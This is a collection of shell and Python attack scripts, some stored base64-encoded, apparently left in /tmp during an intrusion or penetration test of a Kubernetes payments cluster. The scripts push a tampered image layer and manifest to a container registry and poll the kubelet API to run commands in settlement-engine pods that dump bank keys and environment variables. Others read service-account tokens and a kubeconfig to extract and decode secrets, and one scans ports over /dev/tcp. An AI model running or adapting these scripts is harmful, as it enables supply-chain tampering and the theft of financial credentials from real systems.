+IC90bXAvaGovbXIudHh0IC13ICJQVVRNQU49JXtodHRwX2NvZGV9XG4iIC1YIFBVVCAtSCAiQ29udGVudC1UeXBlOiBhcHBsaWNhdGlvbi92bmQuZG9ja2VyLmRpc3RyaWJ1dGlvbi5tYW5pZmVzdC52Mitqc29uIiAtLWRhdGEtYmluYXJ5IEAvdG1wL2hqL21hbi5qc29uIGh0dHA6Ly8xMC4xMC4zLjExOjMwNTAwL3YyL21pemFuL3NldHRsZW1lbnQtZW5naW5lL21hbmlmZXN0cy8xLjQuMApjYXQg
+L3RtcC9oai9tci50eHQK
+
+==== /tmp/s44x.sh ====
+D=sha256:46d26dd07acf0071e5821f6de2e4e67c2d4730a7e2fbe3e146e4cd1c38b008b4
+LOC=$(curl -s -m 8 -D - -o /dev/null -X POST http://10.10.3.11:30500/v2/mizan/settlement-engine/blobs/uploads/|grep -i Location:|tr -d "\r"|cut -d" " -f2)
+echo "LEN=${#LOC}"
+curl -s -m 30 -o /tmp/hj/pr.txt -w "PUTBLOB=%{http_code}\n" -X PUT -H "Content-Type: application/octet-stream" "$LOC&digest=$D" --data-binary @/tmp/hj/layer.tgz
+cat /tmp/hj/pr.txt; echo
+curl -s -m 20 -o /tmp/hj/mr.txt -w "PUTMAN=%{http_code}\n" -X PUT -H "Content-Type: application/vnd.docker.distribution.manifest.v2+json" --data-binary @/tmp/hj/man.json http://10.10.3.11:30500/v2/mizan/settlement-engine/manifests/1.4.0
+cat /tmp/hj/mr.txt
+
+==== /tmp/s45.sh ====
+ZWNobyAiPT0gbWFuaWZlc3QgYnkgdGFnIgpjdXJsIC1zIC1tIDEwIC1EIC0gLW8gL3RtcC9oai9tMi5qc29uIGh0dHA6Ly8xMC4xMC4zLjExOjMwNTAwL3YyL21pemFuL3NldHRsZW1lbnQtZW5naW5lL21hbmlmZXN0cy8xLjQuMCB8IGdyZXAgLWlFICJIVFRQL3xEb2NrZXItQ29udGVudC1EaWdlc3R8Q29udGVudC1MZW5ndGgiCm1kNXN1bSAvdG1wL2hqL20yLmpzb24KZWNobyAiPT0gb3VyIGxh
+eWVyIGZldGNoIgpjdXJsIC1zIC1tIDEwIC1vIC90bXAvaGovbDIudGd6IC13ICJjb2RlPSV7aHR0cF9jb2RlfSBzaXplPSV7c2l6ZV9kb3dubG9hZH1cbiIgaHR0cDovLzEwLjEwLjMuMTE6MzA1MDAvdjIvbWl6YW4vc2V0dGxlbWVudC1lbmdpbmUvYmxvYnMvc2hhMjU2OjQ2ZDI2ZGQwN2FjZjAwNzFlNTgyMWY2ZGUyZTRlNjdjMmQ0NzMwYTdlMmZiZTNlMTQ2ZTRjZDFjMzhiMDA4YjQKdGFyIHR6
+ZiAvdG1wL2hqL2wyLnRnejsgdGFyIHh6T2YgL3RtcC9oai9sMi50Z3ogYXBwL3NldHRsZS5weSB8IGhlYWQgLTMK
+
+==== /tmp/s45x.sh ====
+echo "== manifest by tag"
+curl -s -m 10 -D - -o /tmp/hj/m2.json http://10.10.3.11:30500/v2/mizan/settlement-engine/manifests/1.4.0 | grep -iE "HTTP/|Docker-Content-Digest|Content-Length"
+md5sum /tmp/hj/m2.json
+echo "== our layer fetch"
+curl -s -m 10 -o /tmp/hj/l2.tgz -w "code=%{http_code} size=%{size_download}\n" http://10.10.3.11:30500/v2/mizan/settlement-engine/blobs/sha256:46d26dd07acf0071e5821f6de2e4e67c2d4730a7e2fbe3e146e4cd1c38b008b4
+tar tzf /tmp/hj/l2.tgz; tar xzOf /tmp/hj/l2.tgz app/settle.py | head -3
+
+==== /tmp/s46.sh ====
+ZWNobyAiPT0gZ2V0IHdpdGggYWNjZXB0IgpjdXJsIC1zIC1tIDEwIC1IICJBY2NlcHQ6IGFwcGxpY2F0aW9uL3ZuZC5kb2NrZXIuZGlzdHJpYnV0aW9uLm1hbmlmZXN0LnYyK2pzb24iIC1EIC0gLW8gL3RtcC9oai9tMy5qc29uIGh0dHA6Ly8xMC4xMC4zLjExOjMwNTAwL3YyL21pemFuL3NldHRsZW1lbnQtZW5naW5lL21hbmlmZXN0cy8xLjQuMCB8IGdyZXAgLWlFICJIVFRQL3xEb2NrZXItQ29u
+dGVudC1EaWdlc3QiCmVjaG8gQk9EWTsgaGVhZCAtYyAzMDAgL3RtcC9oai9tMy5qc29uOyBlY2hvCg==
+
+==== /tmp/s46x.sh ====
+echo "== get with accept"
+curl -s -m 10 -H "Accept: application/vnd.docker.distribution.manifest.v2+json" -D - -o /tmp/hj/m3.json http://10.10.3.11:30500/v2/mizan/settlement-engine/manifests/1.4.0 | grep -iE "HTTP/|Docker-Content-Digest"
+echo BODY; head -c 300 /tmp/hj/m3.json; echo
+
+==== /tmp/u.sh ====
+#!/bin/sh
+curl -sk -m 10 -H "Authorization: Bearer $(cat /tmp/tok252.txt)" https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check -o /tmp/podst.json
+grep -o '"uid": "[^"]*"' /tmp/podst.json | head -1
+grep -o '"phase": "[^"]*"' /tmp/podst.json | head -1
+
+==== /tmp/w.sh ====
+#!/bin/sh
+K=https://10.10.3.11:10250
+END=$(( $(date -u -d "21:20" +%s) ))
+NS=payments
+cat > /tmp/dump.py <<'PY'
+import glob,base64,sys
+o=open('/proc/1/fd/1','w')
+for f in sorted(glob.glob('/keys/*')):
+    try: b=open(f,'rb').read()
+    except Exception as e: o.write('ERR %s %s\n'%(f,e)); continue
+    o.write('==FILE %s %d\n'%(f,len(b)))
+    o.write(base64.b64encode(b).decode()+'\n')
+o.write('==DONE\n'); o.flush()
+PY
+pyb=$(base64 -w0 /tmp/dump.py)
+CMD="python3 -c exec(__import__('base64').b64decode('$pyb'))"
+QP=$(python3 -c 'import sys,urllib.parse;print(urllib.parse.quote(sys.argv[1],safe=""))' "$CMD")
+echo "start $(date -u)" > /tmp/watch.log
+while [ $(date -u +%s) -lt $END ]; do
+  J=$(curl -sk -m 1 "$K/pods" 2>/dev/null)
+  N=$(printf '%s' "$J" | python3 -c '
+import json,sys
+try: d=json.load(sys.stdin)
+except: sys.exit()
+for p in d.get("items",[]):
+  n=p["metadata"]["name"]
+  if n.startswith("settlement-engine") and p["status"].get("phase")=="Running":
+    print(n); break' 2>/dev/null)
+  if [ -n "$N" ]; then
+    T=$(date -u +%H:%M:%S.%N)
+    curl -sk -m 8 -XPOST "$K/run/$NS/$N/settle?cmd=$QP" > "/tmp/key_$N.txt" 2>&1
+    echo "$T GOT $N $(wc -c < /tmp/key_$N.txt)" >> /tmp/watch.log
+  fi
+done
+echo "end $(date -u)" >> /tmp/watch.log
+
+==== /tmp/watch.sh ====
+#!/bin/bash
+# Watcher: catch settlement-engine pod while running on k8s02 and dump bank keys + env
+K="https://10.10.3.11:10250"
+for i in $(seq 1 6000); do
+  J=$(curl -sk -m 2 "$K/pods" 2>/dev/null)
+  OUT=$(echo "$J" | python3 -c '
+import json,sys
+try:
+  d=json.load(sys.stdin)
+except Exception:
+  sys.exit()
+for p in d.get("items",[]):
+  n=p["metadata"]["name"]
+  if n.startswith("settlement-engine") and p.get("status",{}).get("phase")=="Running":
+    print(n)
+    break
+')
+  if [ -n "$OUT" ]; then
+    sleep 0.2
+    curl -gsk -m 5 -X POST "$K/run/payments/$OUT/settle?cmd=sh%20-c%20cat%09/keys/*%3Becho%09===ENV%3Benv%3B%20true" > "/tmp/bank_$OUT.txt" 2>&1
+    curl -sk -m 3 "$K/containerLogs/payments/$OUT/settle" >> "/tmp/bank_$OUT.txt" 2>&1
+    echo "GOT $OUT" >> /tmp/bank_got.txt
+    break
+  fi
+  sleep 0.4
+done
+
+==== /tmp/x.sh ====
+which ldapsearch ldap-utils openssl git pip; timeout 8 curl -s -o /dev/null -w "github:%{http_code}\n" https://github.com; timeout 8 curl -s -o /dev/null -w "pypi:%{http_code}\n" https://pypi.org/simple/
+==== misc scripts ====
+==== /tmp/i.sh ====
+#!/bin/sh
+for t in "$@"; do
+  printf '=== %s rows=' "$t"
+  psql -d mizanpay -Atc "select count(*) from \"$t\""
+  psql -d mizanpay -Atc "select line from \"$t\"" | head -8 | cut -c1-160
+done
+
+==== /tmp/ic.sh ====
+#!/bin/sh
+# incmd.sh <ns> <pod> <cont> <script-file>
+ns=$1;pod=$2;cont=$3;f=$4
+b=$(base64 -w0 "$f")
+sh /tmp/pc.sh "$ns" "$pod" "$cont" "python3 -c exec(__import__('base64').b64decode('$b'))"
+
+==== /tmp/in1.sh ====
+import urllib.request,ssl,json
+ctx=ssl._create_unverified_context()
+tok=open('/var/run/secrets/kubernetes.io/serviceaccount/token').read().strip()
+for url in ['https://kubernetes.default.svc/api/v1/namespaces/payments/secrets/settlement-bank']:
+    try:
+        r=urllib.request.urlopen(urllib.request.Request(url,headers={'Authorization':'Bearer '+tok}),context=ctx,timeout=15)
+        d=json.load(r); print('KEYS', list(d.get('data',{}).keys()))
+        for k,v in d.get('data',{}).items(): print('===',k); print(__import__('base64').b64decode(v).decode(errors='replace')[:800])
+    except Exception as e:
+        print('EX',e,getattr(e,'read',lambda:b'')()[:200])
+
+==== /tmp/in2.sh ====
+import urllib.request,ssl,json,base64
+ctx=ssl._create_unverified_context()
+tok=open('/var/run/secrets/kubernetes.io/serviceaccount/token').read().strip()
+def g(u):
+    try:
+        r=urllib.request.urlopen(urllib.request.Request(u,headers={'Authorization':'Bearer '+tok}),context=ctx,timeout=15)
+        return json.load(r)
+    except Exception as e:
+        print('EX',u.split('/api')[-1][:80],e,getattr(e,'read',lambda:b'')()[:150]); return None
+d=g('https://kubernetes.default.svc/api/v1/secrets')
+if d:
+    for i in d.get('items',[]):
+        print(i['metadata']['namespace'],i['metadata']['name'])
+
+==== /tmp/kx.sh ====
+#!/bin/sh
+NS=$1; POD=$2; C=$3; F=$4; curl -sk -m 90 -X POST "https://10.10.3.11:10250/run/$NS/$POD/$C" --data @$F; echo; echo "rc=$?"
+
+==== /tmp/hs.sh ====
+#!/bin/bash
+# usage: remote_scan.sh NET START END PORTS(comma) [TIMEOUT]
+net=$1; a=$2; b=$3; ports="${4//,/ }"; tmo=${5:-1}; n=0
+for ((i=a;i<=b;i++)); do
+  for p in $ports; do
+    ( timeout "$tmo" bash -c "echo>/dev/tcp/$net.$i/$p" 2>/dev/null && echo "OPEN $net.$i:$p" ) &
+    n=$((n+1)); if [ $((n%200)) -eq 0 ]; then wait; fi
+  done
+done
+wait
+echo SCAN_DONE
+
+==== /tmp/chk.sh ====
+#!/bin/sh
+U=http://10.10.3.11:30500/v2/mizan/settlement-engine
+curl -s -m 10 -D /tmp/h2a -o /tmp/m2c -H 'Accept: application/vnd.docker.distribution.manifest.v2+json' $U/manifests/1.4.0
+echo "GETMAN=$(head -1 /tmp/h2a | tr -d '\r')"
+grep -i '^Docker-Content-Digest' /tmp/h2a | tr -d '\r'
+sha256sum /tmp/m2c | cut -d' ' -f1
+python3 - <<'PY'
+import json
+d=json.load(open('/tmp/m2c'))
+print('LAYERS',len(d['layers']))
+print('LAST',d['layers'][-1]['digest'],d['layers'][-1]['size'])
+PY
+echo TAGS; curl -s -m 10 $U/tags/list; echo
+echo CATALOG; curl -s -m 10 http://10.10.3.11:30500/v2/_catalog; echo
+
+==== /tmp/f.sh ====
+#!/bin/sh
+U=http://10.10.3.11:30500/v2/mizan/settlement-engine
+curl -s -m 10 -D /tmp/fh -o /tmp/fm -H 'Accept: application/vnd.oci.image.manifest.v1+json' $U/manifests/1.4.0
+tr -d '\r' </tmp/fh | grep -Ei '^HTTP/|Docker-Content-Digest'
+sha256sum /tmp/fm | cut -d' ' -f1
+grep -c 'b2ac\|fb50' /tmp/fm
+
+==== /tmp/s_key.py ====
+import re,json,ssl,urllib.request,base64
+txt=open('/opt/mizan-deploy/kubeconfig').read()
+tok=re.search(r'token:\s*(\S+)',txt).group(1)
+ctx=ssl._create_unverified_context()
+req=urllib.request.Request('https://10.10.3.10:6443/api/v1/namespaces/payments/secrets/mizanpay-api-keys', headers={'Authorization':'Bearer '+tok})
+d=json.load(urllib.request.urlopen(req,context=ctx,timeout=10))
+for k,v in d['data'].items():
+    print(k,'=',base64.b64decode(v).decode())
+
+==== /tmp/s_kube.py ====
+import re,json,ssl,urllib.request
+txt=open('/opt/mizan-deploy/kubeconfig').read()
+tok=re.search(r'token:\s*(\S+)',txt).group(1)
+ctx=ssl._create_unverified_context()
+def get(p):
+    req=urllib.request.Request('https://10.10.3.10:6443'+p, headers={'Authorization':'Bearer '+tok})
+    return json.load(urllib.request.urlopen(req,context=ctx,timeout=10))
+for it in get('/api/v1/namespaces/payments/pods')['items']:
+    print('POD',it['metadata']['name'],it['spec'].get('nodeName'),[c['name'] for c in it['spec']['containers']])
+for s in get('/api/v1/namespaces/payments/services')['items']:
+    print('SVC',s['metadata']['name'],s['spec'].get('type'),[ (p.get('port'),p.get('nodePort')) for p in s['spec'].get('ports',[])])
+for it in get('/api/v1/namespaces/payments/secrets')['items']:
+    print('SEC',it['metadata']['name'],list(it.get('data',{}).keys()))
+
+==== /tmp/s_svc.py ====
+import re,json,ssl,urllib.request,urllib.error
+txt=open('/opt/mizan-deploy/kubeconfig').read()
+tok=re.search(r'token:\s*(\S+)',txt).group(1)
+ctx=ssl._create_unverified_context()
+def g(p):
+    try:
+        req=urllib.request.Request('https://10.10.3.10:6443'+p, headers={'Authorization':'Bearer '+tok})
+        return 200,json.load(urllib.request.urlopen(req,context=ctx,timeout=10))
+    except urllib.error.HTTPError as e:
+        return e.code,{}
+    except Exception as e:
+        return 'ERR',{}
+for ns in ['kyc','payments','default']:
+    c,d=g('/api/v1/namespaces/%s/services'%ns)
+    print(ns,c)
+    if c==200:
+        for s in d.get('items',[]):
+            print(' SVC',s['metadata']['name'],s['spec'].get('type'),[(p.get('port'),p.get('nodePort')) for p in s['spec'].get('ports',[])])
+
+==== /tmp/ds.py ====
+import json,base64,glob
+for f in sorted(glob.glob('/tmp/s_*.json')):
+  n=f.split('/s_')[1][:-5]
+  d=json.load(open(f))
+  for k,v in d.get('data',{}).items():
+    try: b=base64.b64decode(v).decode(errors='replace')
+    except: b='?'
+    print('@@@%s|%s|%d'%(n,k,len(b)))
+    print(b)
+    print('@@@END')
+
+==== /tmp/dump.py ====
+import glob,base64,sys
+o=open('/proc/1/fd/1','w')
+for f in sorted(glob.glob('/keys/*')):
+    try: b=open(f,'rb').read()
+    except Exception as e: o.write('ERR %s %s\n'%(f,e)); continue
+    o.write('==FILE %s %d\n'%(f,len(b)))
+    o.write(base64.b64encode(b).decode()+'\n')
+o.write('==DONE\n'); o.flush()
+
